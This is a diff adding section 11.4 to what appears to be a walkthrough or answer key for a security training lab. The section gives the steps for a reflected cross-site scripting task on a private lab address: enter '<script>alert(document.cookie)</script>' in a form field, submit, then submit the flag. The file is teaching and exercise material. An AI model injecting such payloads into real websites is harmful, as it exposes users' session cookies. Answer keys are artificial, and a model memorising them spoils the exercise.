@@ -31,3 +31,12 @@
 #If the task does not complete automatically, open http://192.168.100.11/status and submit the flag on the platform
 ```
 
+## 11.4
+```bash
+#Open http://192.168.100.11/reflected/ in the browser
+#Enter the following payload in the name field:
+<script>alert(document.cookie)</script>
+#Submit the form (an alert displaying the cookie appears)
+#Click OK
+#If the task does not complete automatically, open http://192.168.100.11/status and submit the flag on the platform
+```
